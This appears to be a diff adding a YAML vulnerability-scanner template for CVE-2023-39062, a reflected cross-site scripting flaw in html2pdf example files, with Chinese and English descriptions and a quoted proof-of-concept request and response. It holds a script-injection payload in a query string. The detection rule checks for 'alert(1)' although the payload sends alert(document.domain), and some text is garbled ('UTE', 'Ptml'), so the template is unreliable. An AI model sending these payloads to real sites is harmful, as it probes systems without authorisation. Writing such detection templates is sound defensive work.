@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-5723'
+Name: 'html2pdf 安全漏洞 (CVE-2023-39062)'
+CVEId: 'CVE-2023-39062'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/html2pdf/examples/exemple09.php?test=/"><script>alert(document.domain)</script>abc/?nom=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】html2pdf 安全漏洞 (CVE-2023-39062)
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2023-39062%3Cbr%3E
+  Spipu Ptml 2 PDF < 5.2.8 -示例文件中的XSS漏洞。%3C/p%3E
+  %3Ch1%3E# 时间线%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3E向供应商报告的漏洞日期：2023年7月18日%3C/li%3E
+  %3Cli%3E新的固定5.2.8版本发布日期：2023年7月18日%3C/li%3E
+  %3Cli%3E公开披露日期：2023年8月23日%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E##描述%3C/p%3E
+  %3Cp%3ESpipu Ptml2PDF示例文件中的跨站点脚本（XSS）漏洞。此漏洞允许攻击者在当前登录的用户的上下文中执行不受信任的JavaScript代码。%3C/p%3E
+  %3Cp%3E该漏洞存在于传递给“example9.php”和“forms.php”示例文件的任何参数中。%3C/p%3E
+  %3Cp%3E对' forms.php '脚本的请求示例：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /html2pdf/examples/res/forms.php?test=abc"><script>alert(document.domain)</script> HTTP/1.1
+  Host: example.afine.com
+  Cookie: PHPSESSID=oiqo2oopiqt88teqgfb0a23vk0
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/113.0
+  Accept-Language: pl,en-US;q=0.7,en;q=0.3
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  %3C/pre%3E
+  %3Cp%3E服务器响应：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EHTTP/1.1 200 OK
+  Server: Apache
+  Content-Length: 2215
+  Connection: close
+  Content-Type: text/html; charset=UTF-8
+  [...]
+  <page footer="form">
+   <h1>Test de formulaire</h1><br>
+   <br>
+   <form action="http://example.afine.com:443/html2pdf/examples/res/forms.php?test=abc"><scri
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-10043）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110043
+  https://github.com/afine-com/CVE-2023-39062
+  https://github.com/spipu/html2pdf/blob/92afd81823d62ad95eb9d034858311bb63aeb4ac/CHANGELOG.md
+  https://github.com/spipu/html2pdf/blob/92afd81823d62ad95eb9d034858311bb63aeb4ac/CHANGELOG.md%3C/a%3E%3C/li%3E
+  https://nvd.nist.gov/vuln/detail/CVE-2023-39062
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: html2pdf 安全漏洞 (CVE-2023-39062)
+    Description: |
+      【语料描述】html2pdf 安全漏洞 (CVE-2023-39062)
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2023-39062%3Cbr%3E
+      Spipu Ptml 2 PDF < 5.2.8 -示例文件中的XSS漏洞。%3C/p%3E
+      %3Ch1%3E# 时间线%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3E向供应商报告的漏洞日期：2023年7月18日%3C/li%3E
+      %3Cli%3E新的固定5.2.8版本发布日期：2023年7月18日%3C/li%3E
+      %3Cli%3E公开披露日期：2023年8月23日%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E##描述%3C/p%3E
+      %3Cp%3ESpipu Ptml2PDF示例文件中的跨站点脚本（XSS）漏洞。此漏洞允许攻击者在当前登录的用户的上下文中执行不受信任的JavaScript代码。%3C/p%3E
+      %3Cp%3E该漏洞存在于传递给“example9.php”和“forms.php”示例文件的任何参数中。%3C/p%3E
+      %3Cp%3E对' forms.php '脚本的请求示例：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /html2pdf/examples/res/forms.php?test=abc"><script>alert(document.domain)</script> HTTP/1.1
+      Host: example.afine.com
+      Cookie: PHPSESSID=oiqo2oopiqt88teqgfb0a23vk0
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept-Language: pl,en-US;q=0.7,en;q=0.3
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      %3C/pre%3E
+      %3Cp%3E服务器响应：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EHTTP/1.1 200 OK
+      Server: Apache
+      Content-Length: 2215
+      Connection: close
+      Content-Type: text/html; charset=UTF-8
+      [...]
+      <page footer="form">
+       <h1>Test de formulaire</h1><br>
+       <br>
+       <form action="http://example.afine.com:443/html2pdf/examples/res/forms.php?test=abc"><scri
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-10043）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-10043)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-10043). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
